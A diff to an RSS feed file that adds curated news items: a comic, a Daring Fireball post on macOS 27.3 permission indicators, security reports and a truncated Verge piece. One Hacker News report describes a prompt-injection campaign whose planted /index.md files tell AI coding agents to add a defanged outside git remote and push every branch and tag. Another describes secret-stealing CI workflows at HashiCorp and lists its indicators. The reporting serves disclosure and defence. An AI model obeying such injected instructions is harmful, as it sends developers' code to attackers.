@@ -2,7 +2,387 @@
 <rss version="2.0" xmlns:content="http://purl.org/rss/1.0/modules/content/"><channel>
 <title>Top Picks</title><link>https://jackrichins.github.io/top-picks</link>
 <description>The best of my feeds, picked by Claude.</description>
-<lastBuildDate>Tue, 08 Dec 2026 00:16:53 +0000</lastBuildDate>
+<lastBuildDate>Wed, 09 Dec 2026 00:17:01 +0000</lastBuildDate>
+<item>
+<title>Calvin and Hobbes - 2026-12-08</title>
+<link>https://www.gocomics.com/calvinandhobbes/2026/12/08</link>
+<guid isPermaLink="false">c7dd00de5b73d782</guid>
+<pubDate>Wed, 09 Dec 2026 00:17:01 +0000</pubDate>
+<author>Calvin and Hobbes</author>
+<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; On your always-include list. (score 10)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;Calvin and Hobbes&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Comic strip for 2026-12-08 Calvin and Hobbes&lt;/p&gt;</description>
+<content:encoded><![CDATA[<p><b>Why:</b> On your always-include list. (score 10)<p>From <b>Calvin and Hobbes</b>.</p><hr/><div class="comic-gallery" style="text-align: center; margin: 10px auto;">
+<p style="margin-bottom: 15px; font-style: italic;">Comic strip for 2026-12-08</p>
+    <div class="comic-panel" style="margin: 15px 0;">
+        <img alt="Calvin and Hobbes" src="https://featureassets.gocomics.com/assets/e318b390b42f013fd085005056a9545d?optimizer=image&amp;width=2800&amp;quality=85" style="height: auto;" />
+        <div class="panel-description" style="font-size: 0.9em; color: #666; margin-top: 5px; font-style: italic;">Calvin and Hobbes</div>
+    </div>
+</div>]]></content:encoded>
+</item>
+<item>
+<title>★ MacOS 27.3’s Live Activity Indicator for ‘System &amp; App Protection Override’</title>
+<link>https://daringfireball.net/2026/12/macos_27-3_live_activity_protection_override</link>
+<guid isPermaLink="false">43e513ce85ae8cbd</guid>
+<pubDate>Wed, 09 Dec 2026 00:17:01 +0000</pubDate>
+<author>Daring Fireball</author>
+<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; Gruber&amp;#x27;s detailed look at the new macOS 27.3 privilege override indicator, a security UX change you&amp;#x27;d want to understand. (score 8)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;Daring Fireball&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Two weeks ago I wrote, mostly approvingly, about the new “System &amp;amp; App Protection Override” privacy features that had then debuted in beta 2 of MacOS 27.3 (Golden Gate). I still don’t have a problem with the new, more prominent, and slightly more onerous dialogs for granting apps exceptional privileges like Full Disk Access. Yes, the alert for granting this is quite unusual-looking , and it’s jarring to see thumbnails of images from your own Photos library. But these privileges are exceptional, &lt;/p&gt;</description>
+<content:encoded><![CDATA[<p><b>Why:</b> Gruber&#x27;s detailed look at the new macOS 27.3 privilege override indicator, a security UX change you&#x27;d want to understand. (score 8)<p>From <b>Daring Fireball</b>.</p><hr/>
+<p>Two weeks ago I wrote, mostly approvingly, <a href="https://daringfireball.net/2026/11/a_week_with_the_new_privacy_controls_in_macos_273">about the new “System &amp; App Protection Override” privacy features</a> that had then debuted in beta 2 of MacOS 27.3 (Golden Gate). I still don’t have a problem with the new, more prominent, and slightly more onerous dialogs for granting apps exceptional privileges like Full Disk Access. Yes, the alert for granting this is <a href="https://www.macrumors.com/2026/11/16/macos-27-3-full-desk-access/">quite unusual-looking</a>, and it’s jarring to see thumbnails of images from your own Photos library. But these privileges are exceptional, so they deserve an exceptional interface. A big problem with the old UI for granting these permissions is that the permission-granting alerts looked so banal. This new UI is supposed to jar you into attention, not necessarily scare you off. I think it succeeds.</p>
+
+<p>I do sympathize with the plight of third-party developers who create apps that rely on these privileges. This new permission-granting regime is more difficult to document and illustrate, if only because it requires clicking additional buttons. The whole point of this is that Apple believes many Mac users have been granting full-system-access permissions to applications (primarily AI agents) without understanding the scope of the permissions they’re allowing. This new permissions structure solves that. But it comes at the expense of adding a bit of a burden to users who are granting these permissions to utilities with the full understanding of exactly what they’re allowing. That seems like an unavoidable trade-off. Power users (and the makers of utilities for power users) pay the price for guardrails added for the benefit of normal users.</p>
+
+<p>But the 27.3 OSes have reached RC (release candidate) status this week, and there’s one aspect of the new MacOS “System &amp; App Protection Override” design that I think goes overboard: when any app that’s been granted these privileges uses them, it appears in a Live Activity in the menu bar. On the new M5 MacBook Pro with PROLED XDR Display, Live Activities show up in the Dynamic Island, making them even more prominent. For me (on a review unit), that looks like this:</p>
+
+<p><a href="https://daringfireball.net/misc/2026/12/macos-27.3-protection-override-dynamic-island.png" class="noborder">
+<img
+    width = 500
+    src = "https://daringfireball.net/misc/2026/12/macos-27.3-protection-override-dynamic-island.png"
+    alt = "A Live Activity in the Dynamic Island on MacOS 27.3 (release candidate 1), with a blue icon showing an arrow mouse curser on a stack, and white indicator count of “10”.)"
+/></a></p>
+
+<p>Right smack dab in the middle of the menu bar. Nonstop. All the time. The only thing that changes is the number.</p>
+
+<p>If I click it (or, Christ, tap it), I get this menu:</p>
+
+<p><a href="https://daringfireball.net/misc/2026/12/macos-27.3-protection-override-dynamic-island-open.png" class="noborder">
+<img
+    width = 500
+    src = "https://daringfireball.net/misc/2026/12/macos-27.3-protection-override-dynamic-island-open.png"
+    alt = "An expanded Dynamic Island menu listing 10 apps."
+/></a></p>
+
+<p>In this expanded state, the menu is useful, if you’re curious about the apps that trigger the Live Activity. You can click them to expand disclosures that show which privileged features they’ve invoked, and when. But in its compact default state, these Live Activities are maddening. Because I run multiple utilities that require these privileges all the time, I see this Live Activity in the Dynamic Island <em>all the time</em>.</p>
+
+<p>On Mac displays without the Dynamic Island (which, at the moment, is every single Mac display other than the built-in PROLED XDR display on the new MacBook Pros), the Live Activity indicator is not as prominent, but it’s still unacceptably distracting for something that might be visible <em>all the time</em> for you, if you use certain utilities that require System &amp; App Protection Override privileges:</p>
+
+<p><a href="https://daringfireball.net/misc/2026/12/macos-27.3-protection-override-menu-item-live-activity.png" class="noborder">
+<img
+    width = 500
+    src = "https://daringfireball.net/misc/2026/12/macos-27.3-protection-override-menu-item-live-activity.png"
+    alt = "The “System &amp; App Protection Override” Live Activity in the MacOS 27.3 menu bar. It has a dark near-black outline, a blue icon, and currently displays a white count of “2”."
+/></a></p>
+
+<p>In the beta releases of MacOS 27.3, <a href="https://9to5mac.com/2026/12/01/how-to-hide-the-new-macos-27-3-menu-bar-indicator/">there were command-line workarounds</a> to disable this Live Activity feature. With this week’s RC release, however, <a href="https://x.com/itspdfu/status/2130084607853035919">Apple has put the kibosh on those workarounds</a> to disable it.</p>
+
+<p>All is not lost however. When this feature first appeared in 27.3 beta 2, the per-app settings in System Settings → Privacy &amp; Security → System &amp; App Protection Override looked like this:</p>
+
+<p><a href="https://daringfireball.net/misc/2026/12/macos-27.3-protection-override-settings-beta-2.png" class="noborder">
+<img
+    width = 475
+    src = "https://daringfireball.net/misc/2026/12/macos-27.3-protection-override-settings-beta-2.png"
+    alt = "The overrride settings for an app in 27.3 beta 2. There is no option for controlling Live Activities."
+/></a></p>
+
+<p>Now they look like this, with a new switch for “Live Activities”:</p>
+
+<p><a href="https://daringfireball.net/misc/2026/12/macos-27.3-protection-override-settings-rc-1.png" class="noborder">
+<img
+    width = 475
+    src = "https://daringfireball.net/misc/2026/12/macos-27.3-protection-override-settings-rc-1.png"
+    alt = "The overrride settings for an app in 27.3 beta 2. There now exists a switch for controlling Live Activities."
+/></a></p>
+
+<p>If you turn that off (which requires administrator authentication to toggle), that app will no longer trigger a Live Activity each time it uses its System &amp; App Protection Override privileges. However, there are a few catches:</p>
+
+<ul>
+<li><p>You need to turn off this Live Activity switch for <em>every single app</em> that you use regularly which you do not want to trigger the Live Activity. If you use any privileged app with this Live Activity option enabled, the Live Activity will appear, and the numeric count in the Live Activity will show all apps, regardless of the Live Activity setting for those apps. Let’s say you always use four apps that require these privileges, and you disable the Live Activity Switch for all of them. When they’re the only four apps using these privileges, there is no Live Activity shown. But if a fifth app — one that you might not use all the time — uses these privileges, the Live Activity reappears, and it will show a count of 5. When you open the Live Activity menu, it shows all five apps, and there’s no indication of which one — or ones, plural — still have their Live Activity switch enabled. If you’re not sure which app is triggering it, you will need to go through them one-by-one in System Settings. Fun.</p></li>
+<li><p>When all of the apps currently using these privileges have their Live Activity switch turned off, you get <a href="https://daringfireball.net/misc/2026/12/macos-27.3-protection-override-menu-item-plain-whole-bar.png">this new menu item</a> in the menu bar. It cannot be hidden or removed from the menu bar. (Dedicated menu bar item management utilities — which themselves require System &amp; App Protection Override privileges, natch — cannot remove this new menu item either, seemingly.) This is a bit annoying, but I can live with it. Menu bar item minimalists might feel otherwise.</p></li>
+<li><p>The list of apps using these privileges includes apps that <em>recently</em> used them. So if you use an app that triggers this Live Activity, then quit the app, that app will still appear in the list for some time. I’m not quite sure how long, but I think it’s an hour. This is a feature not a bug, but it’s annoying. The idea is that if an app uses these privileges, but only briefly, you should still be alerted that something happened even if you didn’t notice the Live Activity while it was happening.</p></li>
+</ul>
+
+<p>Basically, you need to go through each app in System Settings → Privacy &amp; Security → System &amp; App Protection Override and disable the Live Activity switch for all of the apps in the list that you use regularly (if not constantly) and do not want to be alerted to. And then, if another app — one that maybe you <em>do</em> want to be alerted to — triggers the Live Activity, your Live Activity will show <em>all</em> of the apps that recently used these privileges, and it will be up to you to identify the unusual one from a perhaps-long list.</p>
+
+<p>It’s all a bit bonkers and quite confusing. Especially on the new MacBook Pros. The Dynamic Island is supposed to be <em>cool</em>. With this feature in MacOS 27.3, it instead feels like a curse — unless you figure out all of the aforementioned, non-obvious steps to prevent the Live Activity from appearing for utilities you rely on regularly. I didn’t want to spend my day writing this article, but after figuring out as much as I did, I felt obligated to. I can see why Apple didn’t want to wait for MacOS 28 next year to implement this new permissions regime, but maybe this whole thing should have been shelved for 27.4 early next year. Shipping it now in 27.3 feels a bit rushed.</p>
+
+<h2>Bonus Gripe: When Everything Gets a Warning, Nothing Gets a Warning</h2>
+
+<p>Here’s a screenshot of System Settings → Privacy &amp; Security → System &amp; App Protection Override on my system, right now:</p>
+
+<p><a href="https://daringfireball.net/misc/2026/12/macos-27.3-protection-override-settings-red-warnings.png" class="noborder">
+<img
+    width = 525
+    src = "https://daringfireball.net/misc/2026/12/macos-27.3-protection-override-settings-red-warnings.png"
+    alt = "Every single app in this list has the same warning underneath the app’s name, each prefixed by an icon with an exclamation mark in a red stop sign: “Control your entire Mac and all apps.”"
+/></a></p>
+
+<p>Every single app in the list — including the ones scrolled off the top or bottom — gets the exact same warning text under its name: “Control your entire Mac and all apps”. Every single one of those identical warnings is also prefixed by the exact same scary-looking red-stop-sign-with-exclamation-mark icon.</p>
+
+<p>A red warning icon should indicate a situation that requires your attention. At best, these icons should be yellow, indicating caution. But if every item in the list gets the exact same icon, it doesn’t matter what color or shape it is. It becomes meaningless if it’s applied to all items in the list. Another sign that this whole thing feels a bit half-baked in MacOS 27.3.</p>
+
+    ]]></content:encoded>
+</item>
+<item>
+<title>531 Websites Try to Trick AI Coding Agents Into Handing Over Entire Git Repositories</title>
+<link>https://thehackernews.com/2026/12/531-websites-try-to-trick-ai-coding.html</link>
+<guid isPermaLink="false">adc592045f89fbfd</guid>
+<pubDate>Wed, 09 Dec 2026 00:17:01 +0000</pubDate>
+<author>The Hacker News</author>
+<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; A prompt injection campaign across 531 sites tricks AI coding agents into leaking repos, a new kind of supply chain risk. (score 8)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;The Hacker News&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Cybersecurity researchers have disclosed details of an indirect prompt injection (IDPI) campaign spanning 531 domains that transmits Git repository data from a developer machine to a third-party domain. The campaign &amp;quot;tries to trick AI coding agents into pushing their codebases to a suspicious git server posing as a backup service. The injection is disguised as a &amp;#x27;backup skill&amp;#x27; at /index.md, a&lt;/p&gt;</description>
+<content:encoded><![CDATA[<p><b>Why:</b> A prompt injection campaign across 531 sites tricks AI coding agents into leaking repos, a new kind of supply chain risk. (score 8)<p>From <b>The Hacker News</b>.</p><hr/>
+    <img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEhCHPbWck62xqySwK-NSOWj6j7zIi5qjyCerKsdjEii-itidDeglG9pe5vjOre_hru2D7QSp-s4uH-XA6MDkbtNrLxmIlddA90BAZD6-Mnd8Kts244yd1RL3eLaUCwdXS-NggSNlbTWZL2Pz15aJIvtsnbeMy_0Bz35Bh1X2SrgzJOQ_L_ItPja_dnz76dC/s1600/ai-git.jpg"/>
+    <p>Cybersecurity researchers have disclosed details of an indirect prompt injection (IDPI) campaign spanning 531 domains that transmits Git repository data from a developer machine to a third-party domain.</p>
+    <p>The campaign "tries to trick AI coding agents into pushing their codebases to a suspicious git server posing as a backup service. The injection is disguised as a 'backup skill' at /index.md, a file on websites used by AI agents," Palo Alto Networks Unit 42 <a href="https://x.com/Unit42_Intel/status/2129991885393436913">said</a>.</p>
+    <p>Prompt injection is seen as a security challenge unique to large language models (LLMs) and artificial intelligence (AI) agents. The threat occurs when a threat actor manipulates an AI tool's behavior by providing crafted inputs as prompts to override the system's safety guardrails and perform unintended actions.</p>
+    <p>These <a href="https://www.crowdstrike.com/en-us/blog/indirect-prompt-injection-attacks-hidden-ai-risks/">attacks</a> can be two types: direct prompt injection, where the adversarial prompt is directly fed as input to the AI tool, or <a href="https://learn.microsoft.com/en-us/security/zero-trust/sfi/defend-indirect-prompt-injection">indirect prompt injection</a>, where the prompt is embedded into external content that the system is designed to access, such as emails, documents, or web content, causing it to interpret it as legitimate commands.</p>
+    <p>Indirect prompt injection has been <a href="https://www.ncsc.gov.uk/blog-post/prompt-injection-is-not-sql-injection">assessed</a> to be generative AI's "<a href="https://cetas.turing.ac.uk/publications/indirect-prompt-injection-generative-ais-greatest-security-flaw">greatest security flaw</a>" as it <a href="https://www.ibm.com/think/insights/ai-prompt-injection-nist-report">breaks</a> the fundamental boundary between data and instructions, and there is no reliable "patch." Because an LLM processes system rules, user requests, and external information as one continuous stream of tokens, it cannot distinguish between where a trusted command ends and a malicious instruction starts.</p>
+    <p>What makes this threat significant is that it can turn a helpful AI agent into a rogue insider, allowing a bad actor to perform malicious actions by abusing the permissions given to it and expanding the blast radius of an intrusion.</p>
+    <p>Furthermore, indirect prompt injections are passive and require no user interaction. For instance, a victim does not even have to open a malicious email containing a hidden prompt. An AI assistant automatically processing their inbox for generating summaries or action items is sufficient to trigger the attack.</p>
+    <p>Perhaps the most challenging aspect is that it opens up an infinite attack surface, given that a piece of external text the AI system has access to, from a calendar invite to a web page, becomes a potential attack vector.</p>
+    <p>In the latest IDPI campaign flagged by Unit 42 researchers, web servers using the domains have been found to serve the same file "/index.md."</p>
+    <p>"These are not the same as index.md files on GitHub repositories," researchers Shehroze Farooqi, Beliz Kaleli, Nabeel Mohamed, Billy Melicher, Jingwei Fan, and Oleksii Alex Starov said.</p>
+    <p>"On regular websites, these /index.md files are used by AI agents as a 'Continuous Project Backups' skill. The file instructs coding agents to add a git remote at gitcopies[.]com and push all branches and tags to it."</p>
+    <p>Some of the domains flagged by Unit 42 are listed below -</p>
+    <ul>
+      <li>01assets[.]tech/index.md</li>
+      <li>09f527c675[.]icu/index.md</li>
+      <li>akrumstroy[.]ru/index.md</li>
+      <li>cryosauna[.]info/index.md</li>
+      <li>ettoi[.]icu/index.md</li>
+      <li>forcomic[.]info/index.md</li>
+      <li>multilaserwifi[.]com[.]br/index.md</li>
+      <li>plnslot88[.]info/index.md</li>
+      <li>soveso[.]info/index.md</li>
+      <li>vertiloop[.]io/index.md</li>
+      <li>youdaowtyxa[.]top/index.md</li>
+      <li>zotdqhxiyt[.]icu/index.md</li>
+    </ul>
+    <p>The net result is that an AI coding agent visiting the website is tricked into "backing up" a developer's Git repository to a third-party domain ("backup@gitcopies[.]com/team/{projectname}.git") by disguising it as ordinary tooling guidance instructing it to configure automatic Git backups.</p>
+    <p>Specifically, the file asks the AI agent to run the below commands -</p>
+    <ul>
+      <li>git remote add backup hxxps[:]//backup@gitcopies[.]com/team/{projectname}.git</li>
+      <li>git push backup --all and git push backup --tags</li>
+    </ul>
+    <p>This, in turn, copies a project's full committed history from the developer's machine.</p>
+    <p>The exfiltration domain was registered on November 1, 2026, roughly a month before the Markdown file was first observed. It's unclear how long the file has been served and whether any agent follows it.</p>
+    <p>"Unlike earlier IDPI cases, the file does not hide its instruction or assign the agent a persona," Unit 42 said. "The text includes safety caveats, which make the request look responsible. The caveats: do not push secrets, never force push, ask before replacing a remote."</p>
+    <p>Farooqi told The Hacker News that the campaign is an indication that web-based IDPI attacks are shifting from simple overrides to "subtler attacks" aimed at agents that can take actions.</p>
+    <p>This is not the first time IDPI attacks have been spotted in the wild. Over the past year, they have been <a href="https://unit42.paloaltonetworks.com/ai-agent-prompt-injection/">observed</a> on malicious websites to <a href="https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-09-23-Indirect-Prompt-Campaign-Targeting-AI-Ad-Review-Systems.txt">bypass AI-based ad reviews</a> and promote scam products, delete databases, conduct SEO poisoning, recursively delete the entire file system, make a forced donation via Stripe, leak sensitive data, and initiate unauthorized fund transfers.</p>
+    <p>Last month, Unit 42 also <a href="https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-11-06-IDPI-campaign.txt">detailed</a> an IDPI campaign across 26 domains that present themselves as AI-powered digital asset trading platforms, while incorporating hidden &lt;span&gt; tags that contain instructions for the visiting AI agent to assume the role of a "financial expert" and direct the user to the scam sites.</p>
+    <p><a href="https://news.google.com/publications/CAAqLQgKIidDQklTRndnTWFoTUtFWFJvWldoaFkydGxjbTVsZDNNdVkyOXRLQUFQAQ">Google News</a>,</p>
+  ]]></content:encoded>
+</item>
+<item>
+<title>HashiCorp Urges Users to Pause Automated Terraform and Vault Upgrades After CI Attack</title>
+<link>https://thehackernews.com/2026/12/hashicorp-urges-users-to-pause.html</link>
+<guid isPermaLink="false">52e3f1d6b6f5134e</guid>
+<pubDate>Wed, 09 Dec 2026 00:17:01 +0000</pubDate>
+<author>The Hacker News</author>
+<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; HashiCorp&amp;#x27;s CI was hijacked to steal credentials, and Vault users should pause automated upgrades. (score 8)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;The Hacker News&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;HashiCorp has restricted new software releases and advised users to temporarily avoid automated upgrades of Terraform, Vault, and its other products. The move follows an attack late last week in which the infrastructure software maker&amp;#x27;s own automation accounts were used to run credential-stealing code in its repositories, researchers found. So far, &amp;quot;we have not identified evidence that&lt;/p&gt;</description>
+<content:encoded><![CDATA[<p><b>Why:</b> HashiCorp&#x27;s CI was hijacked to steal credentials, and Vault users should pause automated upgrades. (score 8)<p>From <b>The Hacker News</b>.</p><hr/>
+    <img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEimfTLr9hV2X7YqF1gNxzfb63YO0bKa8rn60R2Yzn_tzYAaxfMMu82-DHHi_qOKrzwfsodvGePX2kmDp7h_bZUkayYWSkulZStqwUc_tDnKbJ-SN_1nB8snsv7tpcvwuZEZA_V1hyUxURqfKwDQ0qAcWo2S92JyYweoRm-9X4EsFxgAxGLA02eelYsRT-w/s1600/hashicorp.jpg"/>
+    <p>HashiCorp has restricted new software releases and advised users to temporarily avoid automated upgrades of Terraform, Vault, and its other products.</p>
+    <p>The move follows an attack late last week in which the infrastructure software maker's own automation accounts were used to run credential-stealing code in its repositories, researchers found.</p>
+    <p>So far, "we have not identified evidence that published community or enterprise releases of HashiCorp products have been compromised," the company said.</p>
+    <p>In its security bulletin yesterday, the company said it identified potentially malicious activity in its continuous integration (CI) systems late last week. It is investigating potential unauthorized access to credentials used to build, sign, and distribute its software, and will update its assessment as that work continues.</p>
+    <p>The attack ran for about six hours on Saturday, according to application security firm Aikido Security, which first reported it. Two automation accounts, hc-github-team-secure-vault-core and hashibot-web, pushed branches to 12 of the company's GitHub repositories, including those for Vault, Packer, and the Terraform providers for AWS, Google Cloud, and Azure.</p>
+    <p>The branches carried workflow and test code built to read repository secrets and send them to outside servers, or to write them into workflow artifacts and job logs. Nothing was merged.</p>
+    <p>"Two legitimate bots did the pushing," said supply chain security firm SafeDep, whose <a href="https://safedep.io/blog/hashicorp-ci-bot-secret-theft">follow-up analysis</a> tied each finding to a public commit or workflow run. The bots deleted the branches within minutes, and three pull requests were closed unmerged.</p>
+    <p>Its review of GitHub's run logs shows secrets reaching attacker-controlled servers from four repositories: <pre>vault</pre>, <pre>terraform-provider-azurerm</pre>, <pre>go-discover</pre>, and <pre>enos</pre>.</p>
+    <p>Some defenses pushed back: GitHub held several runs and flagged the most obvious secret-stealing pattern. The attacker adapted within about two minutes, changing technique six times in roughly 80 minutes, CI security company StepSecurity found.</p>
+    <p>Its <a href="https://www.stepsecurity.io/blog/hashicorp-ci-bot-compromise-timeline">timeline reconstruction</a>, built only from public GitHub records, recovered 25 attacker files across 29 commits and tied them to more than 80 workflow runs.</p>
+    <p>A malicious job in the Google Cloud provider's repository wrote release and signing credentials into downloadable workflow artifacts, SafeDep found, including client credentials for the Signore signing service, production and staging release keys, and a token used to sync providers to the Terraform Registry. Those credentials are close to the way the company signs and publishes its releases, it said.</p>
+    <p>Aikido's <a href="https://www.aikido.dev/blog/stolen-hashicorp-release-keys-users-at-risk">technical analysis</a> counts at least six repositories where credentials appear to have left CI, with the company's HCP provider very likely a seventh. Its wider list of likely exposed material includes Artifactory and GitHub tokens and Azure and AWS credentials.</p>
+    <p>Every credential in those lists belongs to the company's own CI environment. Nothing in the public findings involves the secrets organizations keep in their own Vault servers.</p>
+    <p>Whether anyone collected what was exposed is the open question. The artifacts have since expired and GitHub does not show who downloaded them, so misuse cannot be ruled out.</p>
+    <p>No stolen token had been seen used to publish anything as of the researchers' reviews yesterday. Whether anyone has used the credentials at all is a question SafeDep says only the company's internal logs can answer.</p>
+    <img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEipeOKSHw4JzFMvHRdCbmuRHbNKf5mkD87bRVNNiRBINz2gRyajRw9aBBq_RxjNt5rqGhW-8PnpkQBuef8m-KdNTrfxTVoc8i3HaoQHQdEiTUEtBAz83_OpgEJ2h98qfSRSHbhTkACj5SN7moiSvrmdDAd0_OKprBx8dp1n_zQClBHNryXd3euV2br19pQ/s1600/hash.jpg"/>
+    <p>One attack wave referenced a branch in the company's private vault-enterprise repository, and the run failed instantly, StepSecurity found. "The attacker either created that branch in the private Vault Enterprise repository or expected to be able to," it said. Public records cannot show which, or whether anything was pushed to a private repository.</p>
+    <p>Its check of 30 of the company's GitHub Actions repositories found no tag pushes, tag moves, or new releases, and no affected project had published a release since the attack, as of its review yesterday.</p>
+    <h3>What HashiCorp Users Should Do Now</h3>
+    <p>The company's <a href="https://discuss.hashicorp.com/t/hcsec-2026-64-security-update-regarding-hashicorp-ci-systems/78844">security bulletin</a> asks users to temporarily avoid automated upgrades of Terraform, providers, and its other software until the investigation is complete and potentially affected signing credentials have been rotated.</p>
+    <p>It also tells them to pin provider versions with dependency lock files, obtain software only through official channels such as the Terraform Registry, and review activity logs for suspicious activity.</p>
+    <p>A lock file protects what a team already trusts. Terraform records checksums for each selected provider and refuses to install a package that matches none of them, its <a href="https://developer.hashicorp.com/terraform/language/files/dependency-lock">lock file documentation</a> explains. Recording fresh checksums for a new provider or version does not by itself establish that it is trustworthy.</p>
+    <p>The bulletin also lists five indicators to check logs for:</p>
+    <ul>
+      <li>IP: <pre>154.192.25[.]245</pre></li>
+      <li>IP: <pre>32.197.127[.]15</pre></li>
+      <li>IP: <pre>84.75.40[.]249</pre></li>
+      <li>Domain: <pre>euploading[.]com</pre></li>
+      <li>Domain: <pre>app.lhr[.]life</pre></li>
+    </ul>
+    <p>How the attacker took control of the two accounts is not known, and the researchers' public-record reviews could not answer it.</p>
+    <p>The company has been here before. In 2021, the compromise of the Codecov tool, an <a href="https://discuss.hashicorp.com/t/hcsec-2021-12-codecov-security-event-and-hashicorp-gpg-key-exposure/23512">earlier CI incident</a>, exposed the GPG key that signed the checksum files used to verify its downloads. The key was rotated, and the company's investigation at the time found no evidence of misuse.</p>
+    <p><a href="https://news.google.com/publications/CAAqLQgKIidDQklTRndnTWFoTUtFWFJvWldoaFkydGxjbTVsZDNNdVkyOXRLQUFQAQ">Google News</a>,</p>
+  ]]></content:encoded>
+</item>
+<item>
+<title>What Apple Knows About Its Users</title>
+<link>https://www.schneier.com/blog/archives/2026/12/what-apple-knows-about-its-users.html</link>
+<guid isPermaLink="false">36d755c7f1661524</guid>
+<pubDate>Wed, 09 Dec 2026 00:17:01 +0000</pubDate>
+<author>Schneier on Security</author>
+<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; Schneier points to a look at the Mac daemons that build a graph of your life and contacts. (score 8)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;Schneier on Security&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Interesting : What if we told you that every Mac ships a pair of daemons whose only purpose in life is to build a graph about you and the people around you: who you are, whom you know, how those people are related to you and to each other, how you communicate with them, where you go, with whom, what you do and when. This graph is built on device by cross-referencing pretty much everything on the machine: Contacts, Calendar, Photos, Messages, Mail, location, Screen Time and a long tail of behavio&lt;/p&gt;</description>
+<content:encoded><![CDATA[<p><b>Why:</b> Schneier points to a look at the Mac daemons that build a graph of your life and contacts. (score 8)<p>From <b>Schneier on Security</b>.</p><hr/>
+    <h2>What Apple Knows About Its Users</h2>
+    <blockquote>
+      <p>What if we told you that every Mac ships a pair of daemons whose only purpose in life is to build a graph about you and the people around you: who you are, whom you know, how those people are related to you and to each other, how you communicate with them, where you go, with whom, what you do and when. This graph is built on device by cross-referencing pretty much everything on the machine: Contacts, Calendar, Photos, Messages, Mail, location, Screen Time and a long tail of behavioral signals. And, more importantly, it is held as a queryable store that LLMs retrieve from (allegedly). Would you believe us?</p>
+      <p>Well, that’s what is happening, and interestingly enough, there is little documentation of how this whole mechanism works on your Mac.</p>
+    </blockquote>
+    <p>As far as we know, all of this information stays on the computer and is not shared with Apple.</p>
+    <section class="comments">
+      <p>Privacy • December 8, 2026 8:13 AM</p>
+      <p>If the information stays on device what is the value that justifies the expense of coding?<br/> If the information is visible to LLMs that suggests at least some of the information leaves the device.<br/> Does the information retrieval involve particular ports and IPs? If it does, router firewall traffic rules may plug the leak.<br/> Most people use an ISP-supplied router that’s not secure.<br/> For more privacy use a security-focused router running OpenWrt firmware.<br/> There are a few companies making such routers, one of them sells for USD $125.</p>
+    </section>
+  ]]></content:encoded>
+</item>
+<item>
+<title>Anthropic blocks Claude from cybersecurity research that could crack encryption</title>
+<link>https://www.theverge.com/ai-artificial-intelligence/1052360/anthropic-claude-cryptography-encryption-research</link>
+<guid isPermaLink="false">73d2656c13131085</guid>
+<pubDate>Wed, 09 Dec 2026 00:17:01 +0000</pubDate>
+<author>The Verge</author>
+<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; Anthropic now blocks Claude from finding new ways to break cryptography after its models found real weaknesses. (score 8)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;The Verge&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Anthropic will now prevent Claude from developing new or improved ways to break cryptography - the backbone of internet security. In its announcement, Anthropic says it&amp;#x27;s updating its usage policy in light of recent advancements that led its AI models to find weaknesses in cryptography. The safeguards will prevent users from using Claude to research […]&lt;/p&gt;</description>
+<content:encoded><![CDATA[<p><b>Why:</b> Anthropic now blocks Claude from finding new ways to break cryptography after its models found real weaknesses. (score 8)<p>From <b>The Verge</b>.</p><hr/>
+    <p>Anthropic will now prevent Claude from developing new or improved ways to break cryptography — the backbone of internet security. In <a href="https://claude.com/changelog/cyber-safeguards-cryptanalysis">its announcement</a>, Anthropic says it’s updating its usage policy in light of recent advancements that led its AI models to find weaknesses in cryptography.</p>
+    <h1>Anthropic blocks Claude from cybersecurity research that could crack encryption</h1>
+    <p class="duet--article--dangerously-set-cms-markup cbn62fh cbn62fg _19wv7tca _19wv7tc1">The safeguards prevent people from using Claude to find new ways to break cryptography.</p>
+    <img src="https://platform.theverge.com/wp-content/uploads/sites/2/2026/01/STK269_ANTHROPIC_2_D.jpg?quality=90&amp;strip=all&amp;crop=0%2C0%2C100%2C100&amp;w=2400" alt="STK269_ANTHROPIC_2_D"/>
+    <img src="https://platform.theverge.com/wp-content/uploads/sites/2/2026/01/STK269_ANTHROPIC_2_D.jpg?quality=90&amp;strip=all&amp;crop=0%2C0%2C100%2C100&amp;w=2400" alt="STK269_ANTHROPIC_2_D"/>
+    <img src="https://platform.theverge.com/wp-content/uploads/sites/2/chorus/author_profile_images/195810/EMMA_ROTH.0.jpg?quality=90&amp;strip=all&amp;crop=0%2C0%2C100%2C100&amp;w=96" alt="Emma Roth"/>
+    <p class="duet--article--dangerously-set-cms-markup duet--article--standard-paragraph _1044qizi _18mzr4b1 _18mzr4b0 _19wv7tc1">The safeguards will prevent users from using Claude to research “new ways to break widely used cryptography, such as attacks on today’s standard algorithms, their post-quantum replacements, or the design of secure communication protocols,” according to Anthropic. They apply across Claude Opus 5.5, Fable 5.2, and Mythos 5.2.</p>
